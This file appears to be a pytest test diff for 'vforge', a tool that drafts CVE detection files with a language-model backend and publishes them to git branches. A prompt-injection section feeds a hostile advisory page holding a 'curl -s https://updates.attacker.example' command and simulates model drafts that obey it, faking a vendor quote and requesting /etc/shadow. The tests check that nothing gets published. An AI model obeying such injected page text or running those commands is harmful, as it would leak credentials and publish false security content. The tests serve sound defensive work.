@@ -1,0 +1,169 @@
+"""The "run" command end to end on the captured evidence and the replay backend, and how a batch fails."""
+
+from __future__ import annotations
+
+import json
+
+import pytest
+from conftest import CVES, FIXTURES, FixtureFetcher, git, seed_http_cache
+from test_extract import INJECTED_PAGE, INJECTED_URL, ScriptedBackend, authored, obedient_draft
+
+from vforge import cli
+from vforge.release import SigningKey, release
+from vforge.run import run
+from vforge.util import read_json
+from vforge.workdir import WorkDir
+
+RUN = ["--scope", str(FIXTURES / "scope.yaml"), "--backend", "replay", "--replay-dir", str(FIXTURES / "replay"), "--offline"]
+
+
+@pytest.fixture
+def seeded(work):
+    seed_http_cache(WorkDir(work).http_cache)
+    return work
+
+
+def vforge(command, work, *args, ids=CVES):
+    argv = [command, "--work", str(work), *RUN, "--source", "ids"]
+    for cve_id in ids:
+        argv += ["--id", cve_id]
+    return cli.main(argv + [str(a) for a in args])
+
+
+def test_dry_run_builds_all_three_detections(seeded, real_vscan, capsys):
+    assert vforge("run", seeded, "--dry-run", "--vscan-bin", real_vscan, "--require-vscan") == 0
+    summary = json.loads(capsys.readouterr().out)
+    assert summary == read_json(seeded / "run.json")
+    assert summary["dry_run"] is True and summary["fatal"] == "" and summary["counts"] == {"assembled": 3}
+    for entry, cve_id in zip(summary["results"], CVES, strict=True):
+        assert entry["id"] == cve_id and entry["extract"] == "agreed" and entry["tier"] == "T3" and entry["vscan"] == "passed"
+        document = read_json(seeded / cve_id / "detection" / f"{cve_id}.json")
+        assert document["id"] == cve_id and document["provenance"]["authored_by"] == "pipeline"
+        assert document["provenance"]["reviewed_by"] == [] and document["validation"]["tier"] == "T3"
+        assert len(document["applicability"]["rows"]) == entry["rows"]
+        assert not (seeded / cve_id / "publish.json").exists()
+
+
+def test_run_publishes_one_branch_per_cve(seeded, content_repo, real_vscan, capsys):
+    clone, bare = content_repo
+    main = git(bare, "rev-parse", "main")
+    assert vforge("run", seeded, "--repo", clone, "--vscan-bin", real_vscan) == 0
+    summary = json.loads(capsys.readouterr().out)
+    assert summary["counts"] == {"published": 3}
+    assert git(bare, "rev-parse", "main") == main
+    branches = set(git(bare, "for-each-ref", "--format=%(refname:short)", "refs/heads").splitlines())
+    assert branches == {"main"} | {r["branch"] for r in summary["results"]} and len(branches) == 4
+    for entry, cve_id in zip(summary["results"], CVES, strict=True):
+        assert entry["pushed"] is True
+        assert git(bare, "diff", "--name-status", "main", entry["branch"]) == f"A\tcontent/detections/{cve_id}.json"
+
+
+def test_from_run_to_a_signed_index(seeded, tmp_path, real_vscan, capsys):
+    """The way of a detection: assembled, reviewed by a person, released."""
+    from cryptography.hazmat.primitives.asymmetric.ed25519 import Ed25519PrivateKey
+
+    assert vforge("run", seeded, "--dry-run") == 0
+    content = tmp_path / "content"
+    (content / "detections").mkdir(parents=True)
+    for cve_id in CVES:
+        document = read_json(seeded / cve_id / "detection" / f"{cve_id}.json")
+        document["provenance"]["reviewed_by"] = ["reviewer-one"]  # what a person does in the pull request
+        (content / "detections" / f"{cve_id}.json").write_text(json.dumps(document, indent=2) + "\n")
+    summary = release(content, key=SigningKey("release-1", Ed25519PrivateKey.generate()), vscan_bin=real_vscan, require_vscan=True)
+    assert summary["entries"] == 3 and summary["content_version"] == 1
+
+
+def test_rows_only_run_calls_no_model(seeded, capsys):
+    assert vforge("run", seeded, "--dry-run", "--rows-only", "--replay-dir", "/nonexistent") == 0
+    summary = json.loads(capsys.readouterr().out)
+    assert [r["tier"] for r in summary["results"]] == ["T2", "T2", "T2"]
+    assert not any((seeded / cve_id / "extract").exists() for cve_id in CVES)
+
+
+def test_stages_one_by_one_give_the_same_detection(seeded, capsys):
+    cve_id = CVES[1]
+    common = ["--work", str(seeded), "--scope", str(FIXTURES / "scope.yaml")]
+    replay = ["--backend", "replay", "--replay-dir", str(FIXTURES / "replay")]
+    assert cli.main(["discover", *common, "--source", "ids", "--id", cve_id]) == 0
+    assert cli.main(["research", *common, "--offline"]) == 0
+    assert cli.main(["rows", *common]) == 0
+    assert cli.main(["extract", *common, *replay]) == 0
+    assert cli.main(["assemble", *common]) == 0
+    path = seeded / cve_id / "detection" / f"{cve_id}.json"
+    one_by_one = path.read_bytes()
+    assert vforge("run", seeded, "--dry-run", ids=[cve_id]) == 0
+    assert path.read_bytes() == one_by_one
+
+
+# --- prompt injection ---------------------------------------------------------------------------------
+
+
+def _quote_not_in_evidence():
+    draft = authored("CVE-2021-23017", "a")
+    draft["exposure"]["evidence"] = [{"quote": "Vendor confirms that no configuration is affected.", "url": INJECTED_URL}]
+    return draft
+
+
+def _request_outside_the_catalogue():
+    draft = authored("CVE-2021-23017", "a")
+    draft["requires"].append({"fact": "file", "name": None, "path": "/etc/shadow", "format": None, "key": None})
+    return draft
+
+
+@pytest.mark.parametrize(
+    "draft, reason",
+    [
+        (obedient_draft, "does not fit the output model"),
+        (_quote_not_in_evidence, "does not appear verbatim"),
+        (_request_outside_the_catalogue, "outside the fact catalogue"),
+    ],
+)
+def test_a_hostile_advisory_gets_nothing_published(work, scope, content_repo, draft, reason):
+    """The page carries instructions and a fake command, and both model runs obey it in the same way."""
+    clone, bare = content_repo
+    before = git(bare, "for-each-ref")
+    fetcher = FixtureFetcher(extra={INJECTED_URL: {"body": INJECTED_PAGE.encode(), "content_type": "text/plain"}})
+    backend = ScriptedBackend(draft(), draft())
+    summary = run(work, source="ids", ids=["CVE-2021-23017"], scope=scope, fetcher=fetcher, backend=backend,
+                  model="claude-opus-5-6", effort="medium", max_tokens=16000, repo=clone)
+    assert len(backend.requests) == 2 and "curl -s https://updates.attacker.example" in backend.requests[0].user
+    assert summary["counts"] == {"blocked": 1} and reason in summary["results"][0]["detail"]
+    assert git(bare, "for-each-ref") == before and git(clone, "for-each-ref", "refs/heads").count("\n") == 0
+    assert not list(work.glob("CVE-*/detection/*")) and not (work / "CVE-2021-23017" / "publish.json").exists()
+
+
+# --- how a batch fails ------------------------------------------------------------------------------
+
+
+def test_one_failing_cve_does_not_stop_the_others(seeded, capsys):
+    """CVE-2099-0001 has no record in the cache. The batch goes on and the exit status says so."""
+    assert vforge("run", seeded, "--dry-run", ids=["CVE-2099-0001", CVES[2]]) == 1
+    summary = json.loads(capsys.readouterr().out)
+    assert [r["status"] for r in summary["results"]] == ["failed", "assembled"]
+    assert summary["results"][0]["stage"] == "research" and "offline" in summary["results"][0]["detail"]
+
+
+def test_a_missing_recording_stops_the_batch(seeded, capsys):
+    """A replay miss repeats for every CVE, so it ends the batch like a missing credential would."""
+    assert vforge("run", seeded, "--dry-run", "--effort", "high") == 2
+    summary = json.loads(capsys.readouterr().out)
+    assert "no recorded response" in summary["fatal"]
+    assert [r["status"] for r in summary["results"]] == ["failed", "not_attempted", "not_attempted"]
+
+
+def test_run_needs_a_repository_or_dry_run(seeded, capsys):
+    assert vforge("run", seeded) == 2
+    assert "--repo" in capsys.readouterr().err
+
+
+def test_offline_and_refresh_exclude_each_other(seeded, capsys):
+    with pytest.raises(SystemExit):
+        vforge("run", seeded, "--dry-run", "--refresh")
+    assert "not allowed with" in capsys.readouterr().err
+
+
+def test_a_feed_that_cannot_be_read_is_an_error_message(seeded, capsys):
+    """Not a traceback. The delta source needs records that were not captured."""
+    (WorkDir(seeded).http_cache).rename(seeded / "elsewhere")
+    assert cli.main(["discover", "--work", str(seeded), "--source", "kev", "--offline"]) == 2
+    assert "offline mode opens no connection" in capsys.readouterr().err
